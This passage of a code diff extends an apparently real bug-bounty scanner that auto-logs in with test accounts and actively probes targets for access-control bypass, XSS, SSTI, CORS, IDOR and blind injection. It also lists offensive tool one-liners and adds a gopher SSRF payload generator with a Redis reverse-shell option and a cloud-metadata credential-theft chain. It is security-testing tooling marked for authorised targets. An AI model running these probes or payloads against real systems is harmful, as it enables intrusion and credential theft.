+    def _login(creds):
+        u, pw = _split_creds(creds)
+        if not (u and pw):
+            return ("", "")
+        if use_browser:
+            cs, pm = auto_login_browser(login_url, u, pw)
+            if cs:
+                return (cs, pm)
+            return auto_login_http(login_url, u, pw, getattr(args, "login_api", ""))  # fallback
+        cs, pm = auto_login_http(login_url, u, pw, getattr(args, "login_api", ""))
+        if not cs and HAS_PLAYWRIGHT:          # HTTP failed → try the browser
+            cs, pm = auto_login_browser(login_url, u, pw)
+        return (cs, pm)
+
+    # Account A
+    if not getattr(args, "auth_a", "") and getattr(args, "creds_a", ""):
+        cs, pm = _login(args.creds_a)
+        if cs and verify_session(cs, check_urls):
+            args.auth_a = cs
+            console.print("  ✓ auto-login A: session captured & verified"
+                          if HAS_RICH else "  auto-login A OK")
+            if pm and not getattr(args, "auth_a_pre_mfa", ""):
+                args.auth_a_pre_mfa = pm
+        else:
+            console.print("  [yellow]✗ auto-login A failed (no verified session — check --login-url/--creds-a or try --login-browser)[/yellow]"
+                          if HAS_RICH else "  auto-login A FAILED")
+    # Account B
+    if not getattr(args, "auth_b", "") and getattr(args, "creds_b", ""):
+        cs, _ = _login(args.creds_b)
+        if cs and verify_session(cs, check_urls):
+            args.auth_b = cs
+            console.print("  ✓ auto-login B: session captured & verified"
+                          if HAS_RICH else "  auto-login B OK")
+        else:
+            console.print("  [yellow]✗ auto-login B failed[/yellow]"
+                          if HAS_RICH else "  auto-login B FAILED")
+    # default the reset-email to A's username when it's an address
+    if not getattr(args, "reset_email", "") and getattr(args, "creds_a", ""):
+        u, _ = _split_creds(args.creds_a)
+        if u and "@" in u:
+            args.reset_email = u
+
+
+def run_auto_manual(result: "ScanResult", scan_urls: list, base_url: str, domain: str,
+                    args) -> list:
+    """Execute the manual playbook across the full discovered surface and return
+    findings. Unauthenticated probes always run (they self-confirm); blind active
+    probes need --active + OOB; auth-bound probes need your test-account creds."""
+    out = []
+    active = bool(getattr(args, "active", False))
+    oob    = getattr(args, "oob", "") or ""
+
+    # Full target surface — every parameterised URL we found, not scan_urls[:3].
+    targets = active_param_targets(result, scan_urls, base_url)
+    ep_urls = list(dict.fromkeys(
+        [_am_resolve(u, base_url) for u in (result.endpoints or [])] + scan_urls))[:40]
+
+    console.print(f"  surface: {len(targets)} parameterised URL(s), {len(ep_urls)} endpoint(s)"
+                  if HAS_RICH else
+                  f"  auto-manual surface: {len(targets)} param URLs, {len(ep_urls)} endpoints")
+
+    # 1) 401/403 → access-control bypass walk, over EVERY discovered endpoint.
+    denied = []
+    for u in ep_urls:
+        try:
+            st, _, _ = http_get(u, follow=False, timeout=8)
+            if st in (401, 403):
+                denied.append(u)
+        except Exception:
+            pass
+    for u in denied[:20]:
+        try:
+            out.extend(detect_access_control_bypass(u))
+        except Exception:
+            pass
+
+    # 2) Self-confirming unauth probes across the param surface (reflection-based).
+    for u in targets:
+        for fn in (detect_open_redirects, detect_reflected_xss, detect_ssti,
+                   detect_cache_poisoning):
+            try:
+                out.extend(fn(u))
+            except Exception:
+                pass
+
+    # 3) CORS reflection on each endpoint (evil + null + subdomain origins).
+    cors_origins = [f"https://evil-{domain}", "https://evil.com", "null",
+                    f"https://{domain}.evil.com"]
+    for u in ep_urls[:12]:
+        try:
+            out.extend(check_cors(u, cors_origins))
+        except Exception:
+            pass
+
+    # 4) Blind injection across the whole param surface → OOB confirm/drop.
+    #    Skip if --deep already covered it this run (dedup would merge, but save work).
+    if active and not getattr(args, "deep", False):
+        for df in run_deep_injection(targets, oob=oob, active=active):
+            out.append(df)
+
+    # 5) Auth-bound recipes (your own accounts only).
+    hdr_a = auth_headers(getattr(args, "auth_a", "") or "")
+    hdr_b = auth_headers(getattr(args, "auth_b", "") or "")
+    if hdr_a or hdr_b:
+        console.print("  auth probes: cross-account IDOR + MFA/step-up"
+                      if HAS_RICH else "  auth-bound probes enabled")
+        try:
+            out.extend(idor_cross_account(result, base_url, hdr_a, hdr_b))
+        except Exception:
+            pass
+    hdr_premfa = auth_headers(getattr(args, "auth_a_pre_mfa", "") or "")
+    if hdr_premfa:
+        try:
+            out.extend(auth_workflow_probe(result, base_url, hdr_premfa))
+        except Exception:
+            pass
+    reset_email = getattr(args, "reset_email", "") or ""
+    if reset_email:
+        try:
+            out.extend(reset_host_injection(base_url, reset_email))
+        except Exception:
+            pass
+    return out
+
 
 # ── NEW: ASCII severity bar chart ─────────────────────────────────────────────
 def print_ascii_chart(findings: list):
@@ -3932,6 +5527,7 @@ def attach_exploitation(result: ScanResult, domain: str, out_dir: Path):
     for f in result.findings:
         f["exploit"] = exploitation_for(f, domain)
         f["framework"] = framework_for(f.get("category") or f.get("type") or "")
+    result.attack_chains = build_attack_chains(result.findings)
     generate_poc_files(result.findings, domain, out_dir)
 
 def generate_markdown(result: ScanResult, out_path: Path):
@@ -3955,6 +5551,26 @@ def generate_markdown(result: ScanResult, out_path: Path):
         c = sev_counts.get(sev,0)
         lines.append(f"| {SEV_EMOJI.get(sev,'')} **{sev}** | {c} |")
     lines += [f"| ✅ Passed | {len(result.passed)} |",""]
+
+    # ── Attack Chains (auto-assembled from the findings present) ──────────────
+    chains = getattr(result, "attack_chains", None)
+    if chains is None:
+        chains = build_attack_chains(result.findings)
+    if chains:
+        lines += ["## 🔗 Attack Chains (auto-assembled)","",
+                  "> Chains whose prerequisites are present in this scan. Each is a hypothesis to "
+                  "prove end-to-end, not a confirmed exploit — validate every step before reporting.",""]
+        for ch in chains:
+            lines.append(f"### {SEV_EMOJI.get(ch.get('severity','Info'),'')} {ch['name']} "
+                         f"({ch.get('severity','Info')})")
+            lines.append(f"*Triggered by:* {', '.join('`'+m+'`' for m in ch.get('matched_on',[]))}  ")
+            if ch.get("impact"):
+                lines.append(f"**Impact:** {ch['impact']}")
+            lines.append("")
+            for i, step in enumerate(ch.get("steps", []), 1):
+                lines.append(f"{i}. {step}")
+            lines.append("")
+        lines += ["---",""]
 
     if result.waf_detected:
         lines += ["## WAF Detection",""]
@@ -4012,8 +5628,10 @@ def generate_markdown(result: ScanResult, out_path: Path):
         if not confirmed:
             lines += ["_No findings survived AI triage as confirmed._", ""]
         for i, t in enumerate(sorted(confirmed, key=lambda x: -x.get("cvss",0)), 1):
+            badge = (f" ✅ cross-model verified (`{t.get('verify_model','')}`)"
+                     if t.get("verify_verdict") == "UPHELD" else "")
             lines += [
-                f"### {i}. {t.get('report_title') or t.get('title','?')}",
+                f"### {i}. {t.get('report_title') or t.get('title','?')}{badge}",
                 "",
                 f"**Final severity:** {t.get('final_severity','?')} | **CVSS:** {t.get('cvss',0):.1f} "
                 f"`{t.get('cvss_vector','')}` | **Bounty est:** {t.get('bounty_estimate','?')}  ",
@@ -4028,6 +5646,19 @@ def generate_markdown(result: ScanResult, out_path: Path):
             if t.get("remediation"):
                 lines += [f"**Remediation:** {t['remediation']}", ""]
             lines += ["---", ""]
+
+        disputed = [t for t in result.ai_triage if t.get("decision") == "DISPUTED"]
+        if disputed:
+            lines += ["## ⚖️ AI Triage — Disputed (two models disagree — verify by hand before submitting)", ""]
+            for t in disputed:
+                lines += [
+                    f"- **{t.get('report_title') or t.get('title','?')}** "
+                    f"(`{t.get('url','')}`) — first model CONFIRMED, "
+                    f"`{t.get('verify_model','')}` called it a false positive.  ",
+                    f"  _Verifier:_ {t.get('verify_reasoning','')}  ",
+                    f"  _Settle it by:_ {t.get('verify_next_step','')}",
+                ]
+            lines += [""]
 
     if result.ai_plan:
         lines += ["## 🤖 AI Attack Plan", "", result.ai_plan, ""]
@@ -4520,6 +6151,21 @@ AI_TRIAGE_SYSTEM = (
     "Judge exploitability and real-world impact, not theory. Output ONLY the JSON asked for."
 )
 
+# v5.9 — cross-model adversarial verification (the "prove, don't dispatch" gate).
+# A SECOND, DIFFERENT model re-judges every CONFIRMED High/Critical finding and
+# actively tries to disprove it. Shared-failure-mode risk drops when the verifier
+# is a genuinely different model than the triager.
+AI_VERIFY_SYSTEM = (
+    "You are an adversarial senior reviewer on a bug-bounty team. A colleague — a "
+    "DIFFERENT AI model — has judged a finding CONFIRMED. Your ONLY job is to try to "
+    "DISPROVE it: argue it is a false positive, out of scope, unreproducible, or "
+    "over-rated. Trust nothing you cannot see in the evidence. Consider mundane "
+    "explanations first: normal same-origin behaviour, a public/health endpoint, a "
+    "WAF block page, self-XSS, a non-exploitable reflection, a version banner without "
+    "a proven exploit. If — after genuinely trying to break it — the finding still "
+    "stands, say UPHELD. Output ONLY the JSON asked for."
+)
+
 def _ai_http_json(url: str, payload: dict, headers: dict, timeout: int = 60):
     import urllib.request as ur
     req = ur.Request(url, data=json.dumps(payload).encode(),
@@ -4629,7 +6275,61 @@ Return JSON: {{"reproduced":true|false,"confidence":0-100,"repro_steps":["..."],
     out["commands"] = p3.get("commands",[]) or []
     return out
 
-def run_ai_triage(findings: list, provider: str, model: str, min_sev: str = "Medium") -> list:
+def ai_second_opinion(primary_provider: str, primary_model: str) -> tuple:
+    """Pick a DIFFERENT model for adversarial verification.
+
+    Prefers a different PROVIDER (true cross-model); falls back to a different model
+    on the same provider. Returns ('','') when no distinct model is available, in
+    which case verification is silently skipped (never blocks triage)."""
+    avail = []  # ordered (provider, model) candidates actually usable right now
+    try:
+        import urllib.request as ur
+        with ur.urlopen(ur.Request("http://localhost:11434/api/tags"), timeout=3) as r:
+            for m in (x.get("name") for x in json.loads(r.read()).get("models", [])):
+                if m:
+                    avail.append(("ollama", m))
+    except Exception:
+        pass
+    if os.environ.get("GROQ_API_KEY"):
+        avail += [("groq", "llama-3.3-70b-versatile"), ("groq", "llama-3.1-8b-instant")]
+    if os.environ.get("ANTHROPIC_API_KEY"):
+        vmodel = os.environ.get("ANTHROPIC_VERIFY_MODEL", "claude-opus-4-8")
+        avail += [("anthropic", vmodel), ("anthropic", "claude-sonnet-5-5")]
+    # 1) a different provider is the strongest check (no shared failure mode)
+    for p, m in avail:
+        if p != primary_provider:
+            return p, m
+    # 2) otherwise a different model on the same provider
+    for p, m in avail:
+        if p == primary_provider and m != primary_model:
+            return p, m
+    return "", ""
+
+
+def ai_adversarial_verify(f: dict, triage: dict, provider: str, model: str) -> dict:
+    """Second-model adversarial re-judge of ONE confirmed finding. Returns the raw
+    verdict JSON (verdict / reasoning / corrected_severity / confidence)."""
+    base = (f"Title: {triage.get('report_title') or triage.get('title','')}\n"
+            f"URL: {triage.get('url','')}\nCategory: {triage.get('category','')}\n"
+            f"Claimed severity: {triage.get('final_severity','?')} "
+            f"(CVSS {triage.get('cvss',0)})\n"
+            f"First-model confidence: {triage.get('confidence','?')}\n"
+            f"Evidence: {(f.get('evidence') or f.get('snippet') or f.get('detail',''))[:500]}\n"
+            f"Repro claimed: {' | '.join(str(s) for s in (triage.get('repro_steps') or [])[:4])}")
+    return ai_parse_json(ai_ask(
+        f"""## ADVERSARIAL VERIFICATION\n{base}\n
+Try to DISPROVE this finding. Is the evidence actually conclusive, or could it be
+normal behaviour, same-origin, a public endpoint, a WAF page, self-XSS, a harmless
+reflection, or a version banner with no proven exploit? Is it realistically in scope?
+Is the severity inflated vs. what the evidence proves?
+Return JSON: {{"verdict":"UPHELD|OVERRATED|FALSE_POSITIVE","reasoning":"2-3 sentences",
+"corrected_severity":"Critical|High|Medium|Low|Info","confidence":0-100,
+"what_would_prove_it":"the one concrete step that would settle it"}}""",
+        provider, model, AI_VERIFY_SYSTEM))
+
+
+def run_ai_triage(findings: list, provider: str, model: str, min_sev: str = "Medium",
+                  verify_provider: str = "", verify_model: str = "") -> list:
     order = {"Critical":0,"High":1,"Medium":2,"Low":3,"Info":4}
     cutoff = order.get(min_sev, 2)
     queue = [f for f in findings if order.get(f.get("severity","Info"),4) <= cutoff]
@@ -4637,7 +6337,30 @@ def run_ai_triage(findings: list, provider: str, model: str, min_sev: str = "Med
     for i, f in enumerate(queue, 1):
         console.print(f"  [{i}/{len(queue)}] triaging: {(f.get('title') or 'finding')[:60]}"
                       if not HAS_RICH else f"  [dim][{i}/{len(queue)}][/dim] {(f.get('title') or 'finding')[:60]}")
-        results.append(ai_triage_finding(f, provider, model))
+        t = ai_triage_finding(f, provider, model)
+        # ── cross-model adversarial verification ──────────────────────────────
+        # Mechanical gate first: only spend a SECOND model on findings the first
+        # model already CONFIRMED at High/Critical — never on rejected/low noise.
+        sev = t.get("final_severity") or t.get("reported_severity") or ""
+        if (verify_provider and verify_model and t.get("decision") == "CONFIRMED"
+                and sev in ("Critical", "High")):
+            v = ai_adversarial_verify(f, t, verify_provider, verify_model)
+            verdict = str(v.get("verdict", "")).upper()
+            t["verify_model"] = f"{verify_provider}/{verify_model}"
+            t["verify_verdict"] = verdict or "ERROR"
+            t["verify_reasoning"] = v.get("reasoning", "")
+            t["verify_next_step"] = v.get("what_would_prove_it", "")
+            if verdict == "FALSE_POSITIVE":
+                # the two models disagree → hold it back, don't auto-submit
+                t["decision"] = "DISPUTED"
+            elif verdict == "OVERRATED":
+                cs = v.get("corrected_severity")
+                if cs:
+                    t["final_severity"] = cs   # stays CONFIRMED, severity corrected
+            # UPHELD: leaves decision CONFIRMED, now cross-model verified
+            console.print(f"       [dim]↳ verify ({verify_provider}): {t['verify_verdict']}[/dim]"
+                          if HAS_RICH else f"       ↳ verify ({verify_provider}): {t['verify_verdict']}")
+        results.append(t)
     return results
 
 def ai_attack_plan(domain: str, findings: list, provider: str, model: str) -> str:
@@ -4742,14 +6465,35 @@ EXTERNAL_TOOLS = [
      "paramspider -d {domain}"),
     ("nuclei",       "scan",      "go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest",
      "nuclei -u https://{domain} -severity low,medium,high,critical -o nuclei.txt"),
+    ("cvemap",       "scan",      "go install github.com/projectdiscovery/cvemap/cmd/cvemap@latest",
+     "cvemap -product nginx,jenkins -severity high,critical -kev -j   # map detected tech → CVE DB (--cvemap)"),
     ("dalfox",       "xss",       "go install github.com/hahwul/dalfox/v2@latest",
      "cat xss_params.txt | dalfox pipe --skip-bav --waf-evasion -o dalfox.txt"),
+    ("kxss",         "xss",       "go install github.com/Emoe/kxss@latest",
+     "cat urls.txt | kxss   # which chars reflect UNencoded (cheap reflection stage)"),
+    ("Gxss",         "xss",       "go install github.com/KathanP19/Gxss@latest",
+     "cat urls.txt | Gxss -c 50 -o reflected.txt   # reflection detection at scale"),
+    ("XSStrike",     "xss",       "git clone https://github.com/s0md3v/XSStrike && pip install -r XSStrike/requirements.txt",
+     "python3 XSStrike.py -u 'https://{domain}/?q=1'   # context-aware payload fuzzing"),
     ("sqlmap",       "sqli",      "pipx install sqlmap  (or apt/brew)",
      "sqlmap -u 'https://{domain}/?id=1' --batch --risk 3 --level 5 --random-agent --tamper=space2comment"),
     ("ghauri",       "sqli",      "pipx install ghauri",
      "ghauri -u 'https://{domain}/?id=1' --batch --dbs"),
+    # NoSQLMap (Python-2, abandoned) retired → native NoSQLi in deep_nosqli_param()
+    # + Payloads/nosqli.txt. Gopherus (Python-2) retired → native make_gopher_payload()
+    # (run: bounty_recon.py --gopher redis-rev ...). SSRFmap stays for binary fastcgi/mysql.
+    ("SSRFmap",      "ssrf",      "git clone https://github.com/swisskyrepo/SSRFmap && python3 -m pip install -r SSRFmap/requirements.txt --break-system-packages",
+     "python3 SSRFmap/ssrfmap.py -r request.txt -p url -m readfiles,portscan,aws,fastcgi   # SSRF automation"),
+    ("SSTImap",      "ssti",      "git clone https://github.com/vladko312/SSTImap && python3 -m pip install -r SSTImap/requirements.txt --break-system-packages",
+     "python3 sstimap.py -u 'https://{domain}/?name=John'   # detect + exploit SSTI (tplmap successor)"),
+    ("tplmap",       "ssti",      "git clone https://github.com/epinna/tplmap && python3 -m pip install -r tplmap/requirements.txt --break-system-packages",
+     "python3 tplmap.py -u 'https://{domain}/?q=1'   # classic SSTI engine detection/exploit"),
+    ("commix",       "cmdi",      "git clone https://github.com/commixproject/commix  (or pipx install commix)",
+     "python3 commix.py -u 'https://{domain}/?q=1' --batch   # automated OS command-injection detect/exploit"),
+    ("lfimap",       "lfi",       "git clone https://github.com/hansmach1ne/lfimap && python3 -m pip install -r lfimap/requirements.txt --break-system-packages",
+     "python3 lfimap.py -U 'https://{domain}/?file=index' -a   # LFI/RFI + PHP wrappers + log poison"),
     ("interactsh-client", "oob",  "go install github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest",
-     "interactsh-client -v    # use the generated OOB domain in blind SQLi/SSRF/XXE/RCE"),
+     "interactsh-client -v    # use the generated OOB domain in blind SQLi/SSRF/XXE/RCE/SSTI"),
     ("trufflehog",   "secrets",   "brew install trufflehog",
      "trufflehog github --org={org} --only-verified"),
     ("wscat",        "websocket", "npm i -g wscat",
@@ -4757,39 +6501,194 @@ EXTERNAL_TOOLS = [
 ]
 
 
+# Standard install dirs for offensive CLIs that often aren't on a subprocess PATH
+# (Go tools land in $GOPATH/bin / ~/go/bin; pipx in ~/.local/bin; brew in its prefix).
+def _tool_search_dirs():
+    dirs = []
+    home = os.path.expanduser("~")
+    gobin = os.environ.get("GOBIN") or os.path.join(os.environ.get("GOPATH", os.path.join(home, "go")), "bin")
+    dirs += [gobin, os.path.join(home, "go", "bin"), os.path.join(home, ".local", "bin"),
+             "/opt/homebrew/bin", "/usr/local/bin", "/usr/local/go/bin",
+             os.path.join(home, ".cargo", "bin")]
+    # de-dupe, keep existing only
+    seen, out = set(), []
+    for d in dirs:
+        if d and d not in seen and os.path.isdir(d):
+            seen.add(d); out.append(d)
+    return out
+
+
+def tool_path(name: str):
+    """Resolve a CLI like shutil.which, but ALSO look in the standard tool dirs
+    (~/go/bin, ~/.local/bin, brew, cargo) so a short subprocess PATH doesn't
+    report installed tools as missing."""
+    p = shutil.which(name)
+    if p:
+        return p
+    for d in _tool_search_dirs():
+        cand = os.path.join(d, name)
+        if os.path.isfile(cand) and os.access(cand, os.X_OK):
+            return cand
+    return None
+
+
+# Clone-based tools: name -> entry script inside the cloned repo dir. These run as
+# `python3 <dir>/<entry>.py`, not as a PATH binary, so they're resolved by locating
+# the checkout (clone_tool_path) rather than shutil.which.
+CLONE_TOOLS = {
+    "SSRFmap":  "ssrfmap.py",
+    "SSTImap":  "sstimap.py",
+    "tplmap":   "tplmap.py",
+    "commix":   "commix.py",
+    "lfimap":   "lfimap/lfimap.py",   # nested entry inside the lfimap checkout
+}
+
+
+def _clone_search_bases():
+    """Common places a tool checkout might live, repo dir first."""
+    home = os.path.expanduser("~")
+    bases = [os.path.dirname(os.path.abspath(__file__)), os.getcwd(), home,
+             os.path.join(home, "tools"), os.path.join(home, "opt"),
+             os.path.join(home, "src"), os.path.join(home, "go", "src"),
+             "/opt", "/usr/local/src"]
+    seen, out = set(), []
+    for b in bases:
+        if b and b not in seen and os.path.isdir(b):
+            seen.add(b); out.append(b)
+    return out
+
+
+def clone_tool_path(name: str):
+    """Find a git-clone tool's entry script (e.g. SSRFmap/ssrfmap.py) in the common
+    checkout locations (case-insensitive dir match). Returns the script path or None."""
+    entry = CLONE_TOOLS.get(name)
+    if not entry:
+        return None
+    for base in _clone_search_bases():
+        cand = os.path.join(base, name, entry)
+        if os.path.isfile(cand):
+            return cand
+        try:
+            for d in os.listdir(base):
+                if d.lower() == name.lower():
+                    c2 = os.path.join(base, d, entry)
+                    if os.path.isfile(c2):
+                        return c2
+        except Exception:
+            pass
+    return None
+
+
 def check_external_tools(domain: str, org: str = "") -> list:
-    """Report which offensive CLIs are installed + target-wired one-liners."""
-    import shutil
+    """Report which offensive CLIs are installed + target-wired one-liners.
+    PATH binaries are resolved via tool_path(); git-clone tools via clone_tool_path()
+    so a present checkout counts as installed (and shows its real run command)."""
     rows = []
     for name, cat, install, oneliner in EXTERNAL_TOOLS:
-        path = shutil.which(name)
+        is_clone = name in CLONE_TOOLS
+        if is_clone:
+            cpath = clone_tool_path(name)
+            installed = bool(cpath)
+            path = cpath or ""
+        else:
+            path = tool_path(name)
+            installed = bool(path)
         try:
             cmd = oneliner.format(domain=domain, org=org or domain.split(".")[0])
         except Exception:
             cmd = oneliner
-        rows.append({"tool": name, "category": cat, "installed": bool(path),
-                     "path": path or "", "install": install, "oneliner": cmd})
+        if is_clone and path:
+            # rewrite to the real checkout path so the one-liner is runnable as-is
+            cmd = re.sub(r'python[23]?\s+\S*?' + re.escape(CLONE_TOOLS[name]),
+                         f"python3 {path}", cmd)
+            if path not in cmd:
+                cmd = f"python3 {path}   # {cmd}"
+        # clone tools stay in the "optional" bucket when NOT found, so a missing
+        # checkout never shows as a scary "missing core tool".
+        optional = is_clone and not installed
+        rows.append({"tool": name, "category": cat, "installed": installed,
+                     "path": path or "", "install": install, "oneliner": cmd,
+                     "optional": optional})
     return rows
 
 
 def print_tool_audit(rows: list):
     present = [r for r in rows if r["installed"]]
-    missing = [r for r in rows if not r["installed"]]
+    missing = [r for r in rows if not r["installed"] and not r.get("optional")]
+    optional = [r for r in rows if not r["installed"] and r.get("optional")]
     if HAS_RICH:
-        console.print(f"\n[bold]External tool audit[/bold] — "
-                      f"[green]{len(present)} installed[/green], [yellow]{len(missing)} missing[/yellow]")
+        head = (f"\n[bold]External tool audit[/bold] — "
+                f"[green]{len(present)} installed[/green], [yellow]{len(missing)} missing[/yellow]")
+        if optional:
+            head += f", [dim]{len(optional)} optional not installed[/dim]"
+        console.print(head)
         for r in present:
-            console.print(f"  [green]✓[/green] {r['tool']:<16} [dim]{r['category']}[/dim]")
+            console.print(f"  [green]✓[/green] {r['tool']:<18} [dim]{r['category']}[/dim]")
         for r in missing:
-            console.print(f"  [yellow]✗[/yellow] {r['tool']:<16} [dim]{r['install']}[/dim]")
+            console.print(f"  [yellow]✗[/yellow] {r['tool']:<18} [dim]{r['install']}[/dim]")
+        for r in optional:
+            console.print(f"  [dim]○ {r['tool']:<18} optional ({r['category']}) — {r['install']}[/dim]")
     else:
-        print(f"\nExternal tools: {len(present)} installed, {len(missing)} missing")
+        print(f"\nExternal tools: {len(present)} installed, {len(missing)} missing, "
+              f"{len(optional)} optional not installed")
         for r in present: print(f"  ✓ {r['tool']} ({r['category']})")
         for r in missing: print(f"  ✗ {r['tool']} — install: {r['install']}")
+        for r in optional: print(f"  ○ {r['tool']} (optional, {r['category']}) — {r['install']}")
 
 
 # Red-team chaining matrix: a lone finding that is "nothing" becomes reportable
 # only when chained. Keep standalone noise OUT of reports; build the chain first.
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.4 — AUTO-CHAINING ENGINE (machine-readable exploit chains)
+# Reads exploit_chains/chains.json and fires a chain when the finding categories it
+# needs are all present in this scan → an "Attack Chains" report section. A chain
+# entry supports "requires" (ALL categories present) and/or "requires_any" (ANY).
+# ══════════════════════════════════════════════════════════════════════════════
+_ATTACK_CHAINS_CACHE = {"data": None}
+
+
+def load_attack_chains():
+    """Load chains.json from the repo (cached). Falls back to a built-in minimal
+    set if the file is missing/corrupt so the engine never hard-fails."""
+    if _ATTACK_CHAINS_CACHE["data"] is not None:
+        return _ATTACK_CHAINS_CACHE["data"]
+    data = []
+    try:
+        p = Path(__file__).resolve().parent / "exploit_chains" / "chains.json"
+        data = json.loads(p.read_text(encoding="utf-8"))
+        if not isinstance(data, list):
+            data = []
+    except Exception:
+        data = [
+            {"id": "ssrf-cloud-rce", "name": "SSRF → Cloud Metadata → RCE",
+             "severity": "Critical", "requires": ["ssrf"],
+             "impact": "SSRF reaches cloud metadata → IAM creds → account pivot.",
+             "steps": ["Confirm SSRF OOB.", "Hit 169.254.169.254.", "Use stolen creds."]},
+        ]
+    _ATTACK_CHAINS_CACHE["data"] = data
+    return data
+
+
+def build_attack_chains(findings):
+    """Return the chains whose prerequisites are satisfied by the current findings,
+    highest-severity first, each annotated with the categories that triggered it."""
+    cats = {f.get("category", "") for f in (findings or [])}
+    out = []
+    for ch in load_attack_chains():
+        req = set(ch.get("requires", []) or [])
+        req_any = set(ch.get("requires_any", []) or [])
+        if not req and not req_any:
+            continue
+        if req and not req.issubset(cats):
+            continue
+        if req_any and not (req_any & cats):
+            continue
+        matched = sorted((req | (req_any & cats)) & cats)
+        out.append({**ch, "matched_on": matched})
+    out.sort(key=lambda c: SEV_ORDER.get(c.get("severity", "Info"), 9))
+    return out
+
+
 REDTEAM_CHAINS = [
     ("Open redirect",         "+ OAuth code theft via redirect_uri",         "ATO (Critical)"),
     ("Subdomain takeover",    "+ OAuth redirect_uri registered on it",       "ATO (Critical)"),
@@ -4833,7 +6732,12 @@ def _manual_md(result: "ScanResult", domain: str, base_url: str, scan_urls: list
 
 > Generated by bounty_recon.py v{VERSION}. **Authorised targets only.**
 > The scanner automates the obvious; THIS file is the by-hand checklist for the
-> leads it can only point at. Proxy everything through Burp/Caddy and confirm by
+> leads it can only point at. **Much of it now runs automatically** — re-run with
+> `--auto-manual` (and `--auth-a/--auth-b` for the account-bound IDOR/MFA/reset
+> probes) to execute the bypass walk, reflection/CORS/redirect/SSTI and blind OOB
+> probes across the whole surface, auto-confirmed. What remains below is what still
+> needs a human: judgement calls, multi-step chains, and anything account-specific.
+> Proxy everything through Burp/Caddy and confirm by
 > hand before reporting. Marker discipline: use a unique random string (not a
 > generic word) so reflection is unambiguous:
 > ```bash
@@ -4978,11 +6882,12 @@ def generate_manual_playbook(result: "ScanResult", domain: str, base_url: str,
 
 
 def main():
+    global OOB_SESSION
     ap = argparse.ArgumentParser(
         description=f"bounty_recon.py v{VERSION} — Bug Bounty Passive Recon & Misconfiguration Scanner",
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
-    ap.add_argument("-t","--target",          required=True, help="Target domain (e.g. example.com)")
+    ap.add_argument("-t","--target",          default=None, help="Target domain (e.g. example.com). Required unless using --gopher.")
     ap.add_argument("--url",                  help="Override base URL for scanning")
     ap.add_argument("--cors-origin",          action="append", default=[], dest="cors_origins")
     ap.add_argument("--nuclei",               action="store_true", help="Run nuclei")
@@ -5002,7 +6907,21 @@ def main():
     ap.add_argument("--wayback",              action="store_true", help="Fetch Wayback Machine parameterised URLs")
     ap.add_argument("--param-mine",           action="store_true", dest="param_mine", help="Mine unique parameter names from all discovered URLs")
     ap.add_argument("--idn",                  action="store_true", help="Check IDN homoglyph domains")
-    ap.add_argument("--cve",                  action="store_true", help="CVE fingerprint detection")
+    ap.add_argument("--cve",                  action="store_true", help="CVE fingerprint detection (version-verified; CISA KEV cross-checked)")
+    ap.add_argument("--no-kev",               action="store_true", dest="no_kev",
+                    help="Skip the CISA KEV catalogue lookup during --cve (offline / no KEV annotation)")
+    ap.add_argument("--ports",                default="", dest="ports",
+                    help="In-process TCP connect scan per live host: top100 | top1000 | a CSV like 22,80,443,8080")
+    ap.add_argument("--cvemap",               action="store_true", dest="cvemap",
+                    help="Enrich findings via the external `cvemap` CLI (if installed), keyed to detected product+version")
+    ap.add_argument("--gopher",               default="", dest="gopher",
+                    help="Generate a gopher:// SSRF→backend payload and exit (native Gopherus replacement): "
+                         "redis | redis-rev | memcached | smtp | zabbix (fastcgi/mysql → use SSRFmap)")
+    ap.add_argument("--gopher-host",          default="127.0.0.1", dest="gopher_host", help="gopher target host (default 127.0.0.1)")
+    ap.add_argument("--gopher-port",          default=None, type=int, dest="gopher_port", help="gopher target port (defaults per service)")
+    ap.add_argument("--gopher-rhost",         default="ATTACKER", dest="gopher_rhost", help="reverse-shell/listener host for redis-rev/smtp")
+    ap.add_argument("--gopher-rport",         default="4444", dest="gopher_rport", help="reverse-shell listener port (default 4444)")
+    ap.add_argument("--gopher-cmd",           default="id", dest="gopher_cmd", help="command for redis/zabbix cron/exec payloads (default: id)")
     ap.add_argument("--cache-poison",         action="store_true", dest="cache_poison", help="Host-override cache-poisoning probe")
     ap.add_argument("--lib-versions",         action="store_true", dest="lib_versions", help="Detect outdated JS libraries (retire.js-lite)")
     ap.add_argument("--xss",                  action="store_true",
@@ -5022,17 +6941,45 @@ def main():
                          "cmdi, NoSQLi, LFI, open-redirect, SSRF, XSS, SSTI. Time/cmdi/OOB probes need --active.")
     ap.add_argument("--oob",                  default="", dest="oob",
                     help="OOB callback host (interactsh/Collaborator) for blind SSRF/cmdi; defaults to --ssrf-callback")
+    ap.add_argument("--no-oob-auto",          action="store_true", dest="no_oob_auto",
+                    help="Disable the auto-spawned managed interactsh session (blind SSRF/RCE then stay UNCONFIRMED)")
     ap.add_argument("--cve-feed",             action="store_true", dest="cve_feed",
                     help="Query the live NVD CVE feed for each detected technology (fresh CVE leads)")
     ap.add_argument("--update-templates",     action="store_true", dest="update_templates",
                     help="Run `nuclei -update-templates` before scanning (grab the newest CVE templates)")
     ap.add_argument("--manual",               action="store_true",
                     help="Write a per-target MANUAL testing playbook (one-liners, bypass matrix, chaining)")
+    ap.add_argument("--auto-manual",          action="store_true", dest="auto_manual",
+                    help="EXECUTE the manual playbook (not just print it): bypass walk + reflection/CORS/"
+                         "redirect/SSTI + blind OOB probes across the whole discovered surface, auto-confirmed")
+    ap.add_argument("--auth-a",               default="", dest="auth_a",
+                    help="Account-A credential for auth-bound probes (bearer token, 'Cookie: …', or 'Header: val')")
+    ap.add_argument("--auth-b",               default="", dest="auth_b",
+                    help="Account-B credential (second test account) — enables cross-account IDOR/BOLA proof")
+    ap.add_argument("--auth-a-pre-mfa",       default="", dest="auth_a_pre_mfa",
+                    help="A session token captured AFTER password but BEFORE 2FA — enables MFA/step-up skip proof")
+    ap.add_argument("--reset-email",          default="", dest="reset_email",
+                    help="Your test-inbox address — enables OOB-confirmed password-reset host-header injection")
+    ap.add_argument("--creds-a",              default="", dest="creds_a",
+                    help="Account-A 'user:pass' — the tool LOGS IN and captures the session for you (no token pasting)")
+    ap.add_argument("--creds-b",              default="", dest="creds_b",
+                    help="Account-B 'user:pass' — second account, for cross-account IDOR via auto-login")
+    ap.add_argument("--login-url",            default="", dest="login_url",
